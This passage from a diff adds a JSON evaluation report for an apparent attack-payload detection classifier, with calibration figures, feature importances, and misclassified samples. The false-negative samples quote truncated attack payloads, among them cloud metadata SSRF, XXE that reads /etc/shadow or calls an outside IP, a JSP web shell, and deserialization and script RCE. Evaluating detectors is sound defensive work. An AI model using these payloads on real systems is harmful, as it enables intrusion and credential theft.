+        "mean_confidence": 0.3909
+      }
+    },
+    "calibration": {
+      "brier_score": 0.169,
+      "expected_calibration_error": 0.159,
+      "calibration_bins": [
+        {
+          "mean_predicted_prob": 0.1388,
+          "true_frequency": 0.25
+        },
+        {
+          "mean_predicted_prob": 0.3434,
+          "true_frequency": 0.1892
+        },
+        {
+          "mean_predicted_prob": 0.4937,
+          "true_frequency": 0.6279
+        },
+        {
+          "mean_predicted_prob": 0.6769,
+          "true_frequency": 0.9565
+        },
+        {
+          "mean_predicted_prob": 0.8845,
+          "true_frequency": 1.0
+        }
+      ]
+    },
+    "false_positives": [
+      {
+        "family": "Benign_Azure_ARM_Get_RG",
+        "prob": 0.7076,
+        "payload": "GET /subscriptions/00000000-0000-0000-0000-000000000000/resourceGroups?api-version=2021-04-01 HTTP/1.1\nHost: management."
+      },
+      {
+        "family": "Benign_SQLite_WAL_Config",
+        "prob": 0.5522,
+        "payload": "PRAGMA journal_mode=WAL; PRAGMA synchronous=NORMAL; PRAGMA foreign_keys=ON;"
+      },
+      {
+        "family": "Benign_Netstat_Port_Diagnostic",
+        "prob": 0.5257,
+        "payload": "netstat -tulnp | grep -E ':(8000|5173|2222)'"
+      },
+      {
+        "family": "Benign_REST_Product_Filter",
+        "prob": 0.5881,
+        "payload": "GET /api/v1/products?category=electronics&min_price=50&max_price=500&sort=rating_desc HTTP/1.1"
+      }
+    ],
+    "false_negatives": [
+      {
+        "family": "SSRF_AWS_IMDSv2",
+        "prob": 0.3701,
+        "payload": "PUT /latest/api/token HTTP/1.1\nHost: 169.254.169.254\nX-aws-ec2-metadata-token-ttl-seconds: 21600"
+      },
+      {
+        "family": "SSRF_GCP_Metadata",
+        "prob": 0.4991,
+        "payload": "POST /fetch HTTP/1.1\n{\"url\": \"http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      },
+      {
+        "family": "GraphQL_Introspection",
+        "prob": 0.4209,
+        "payload": "POST /graphql HTTP/1.1\nContent-Type: application/json\n{\"query\": \"query IntrospectionQuery { __schema { queryType { name "
+      },
+      {
+        "family": "GraphQL_Field_Enumeration",
+        "prob": 0.4677,
+        "payload": "POST /graphql HTTP/1.1\n{\"query\": \"query { __type(name: \\\"User\\\") { fields { name type { name } } } }\"}"
+      },
+      {
+        "family": "GraphQL_Data_Exfil",
+        "prob": 0.47,
+        "payload": "POST /api/v1/gql HTTP/1.1\n{\"query\": \"query { systemLogs(filter: { regex: \\\".*\\\" }) { rawMessage } }\"}"
+      },
+      {
+        "family": "Redis_Lua_Sandbox_Escape",
+        "prob": 0.4464,
+        "payload": "EVAL \"return redis.call('set', 'key', 'val')\" 0"
+      },
+      {
+        "family": "Elasticsearch_Script_RCE",
+        "prob": 0.429,
+        "payload": "POST /_search HTTP/1.1\n{\"query\": {\"script\": {\"script\": \"java.lang.Math.class.forName('java.lang.Runtime').getRuntime().e"
+      },
+      {
+        "family": "NoSQL_Regex_Exfil",
+        "prob": 0.3883,
+        "payload": "POST /api/v1/query HTTP/1.1\n{\"collection\": \"finance\", \"selector\": {\"salary\": {\"$regex\": \"^[0-9]+\"}}}"
+      },
+      {
+        "family": "XXE_Local_File_Disclosure",
+        "prob": 0.4786,
+        "payload": "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/shadow\">]><user><username>&xxe;</username></user>"
+      },
+      {
+        "family": "XXE_PHP_Filter_Exfil",
+        "prob": 0.3997,
+        "payload": "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"php://filter/read=convert.base64-encode/resource=index.php\">]><"
+      },
+      {
+        "family": "XXE_Billion_Laughs_DoS",
+        "prob": 0.3546,
+        "payload": "<?xml version=\"1.0\"?><!DOCTYPE lolz [<!ENTITY lol \"lol\"><!ELEMENT lolz (#PCDATA)><!ENTITY lol1 \"&lol;&lol;&lol;\"><!ENTIT"
+      },
+      {
+        "family": "XXE_Param_Entity_Exfil",
+        "prob": 0.4208,
+        "payload": "<?xml version=\"1.0\" encoding=\"ISO-8859-1\"?><!DOCTYPE foo [<!ELEMENT foo ANY ><!ENTITY % sp SYSTEM \"http://185.220.101.5:"
+      },
+      {
+        "family": "XXE_Expect_RCE",
+        "prob": 0.3404,
+        "payload": "<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY test SYSTEM \"expect://id\">]><root>&test;</root>"
+      },
+      {
+        "family": "JBoss_JMX_Serialized_Exploit",
+        "prob": 0.4337,
+        "payload": "POST /invoker/JMXInvokerServlet HTTP/1.1\nContent-Type: application/octet-stream\n\u00ac\u00ed\u0000\u0005sr\u0000\u0011org.apache.commons..."
+      },
+      {
+        "family": "DotNet_JsonNet_TypeRCE",
+        "prob": 0.2903,
+        "payload": "POST /api/v1/state HTTP/1.1\n{\"$type\": \"System.Windows.Data.ObjectDataProvider, PresentationFramework\", \"MethodName\": \"St"
+      },
+      {
+        "family": "WebShell_JSP_Execution",
+        "prob": 0.3928,
+        "payload": "<% Runtime.getRuntime().exec(request.getParameter(\"cmd\")); %>"
+      },
+      {
+        "family": "Metasploit_Reverse_TCP_Raw_Stager",
+        "prob": 0.4312,
+        "payload": "POST /stager HTTP/1.1\nContent-Type: application/octet-stream\n\u00fc\u00e8\u0082\u0000\u0000\u0000`\u0089\u00e51\u00c0d\u008bP0"
+      },
+      {
+        "family": "SSH_Kex_Malformed_Buffer_Probe",
+        "prob": 0.0333,
+        "payload": "SSH-2.0-OpenSSH_7.4\\x00\\x00\\x00\\x20\\x00\\x00\\x00\\x00\\x90\\x90\\x90\\x90\\x90\\x90\\x90\\x90\\x90\\x90\\x90\\x90\\x90\\x90\\x90\\x90\\x90\\"
+      }
+    ]
+  },
+  "top_feature_importances": [
+    {
+      "rank": 1,
+      "feature": "char_tfidf__ d",
+      "importance": 0.0166
+    },
+    {
+      "rank": 2,
+      "feature": "char_tfidf__ent",
+      "importance": 0.01145
+    },
+    {
+      "rank": 3,
+      "feature": "char_tfidf__ti",
+      "importance": 0.01097
+    },
+    {
+      "rank": 4,
+      "feature": "char_tfidf__0.",
+      "importance": 0.01048
+    },
+    {
+      "rank": 5,
+      "feature": "char_tfidf__pas",
+      "importance": 0.00903
+    },
+    {
+      "rank": 6,
+      "feature": "char_tfidf__ -",
+      "importance": 0.00797
+    },
+    {
+      "rank": 7,
+      "feature": "char_tfidf__e ",
+      "importance": 0.00795
+    },
+    {
+      "rank": 8,
+      "feature": "char_tfidf__nt",
+      "importance": 0.00759
+    },
+    {
+      "rank": 9,
+      "feature": "char_tfidf__st:",
+      "importance": 0.00709
+    },
+    {
+      "rank": 10,
+      "feature": "char_tfidf__sta",
+      "importance": 0.00706
+    },
+    {
+      "rank": 11,
+      "feature": "char_tfidf__.1",
+      "importance": 0.00701
+    },
+    {
+      "rank": 12,
+      "feature": "char_tfidf__tc",
+      "importance": 0.00654
+    },
+    {
+      "rank": 13,
+      "feature": "char_tfidf__te",
+      "importance": 0.00632
+    },
+    {
+      "rank": 14,
+      "feature": "word_tfidf__get",
+      "importance": 0.00617
+    },
+    {
+      "rank": 15,
+      "feature": "char_tfidf__se",
+      "importance": 0.00593
+    },
+    {
+      "rank": 16,
+      "feature": "char_tfidf__assw",
+      "importance": 0.0056
+    },
+    {
+      "rank": 17,
+      "feature": "char_tfidf__.0.0",
+      "importance": 0.00522
+    },
+    {
+      "rank": 18,
+      "feature": "word_tfidf__http",
+      "importance": 0.00514
+    },
+    {
+      "rank": 19,
+      "feature": "char_tfidf__es",
+      "importance": 0.00502
+    },
+    {
+      "rank": 20,
+      "feature": "char_tfidf__ta",
+      "importance": 0.00495
+    }
+  ]
+}
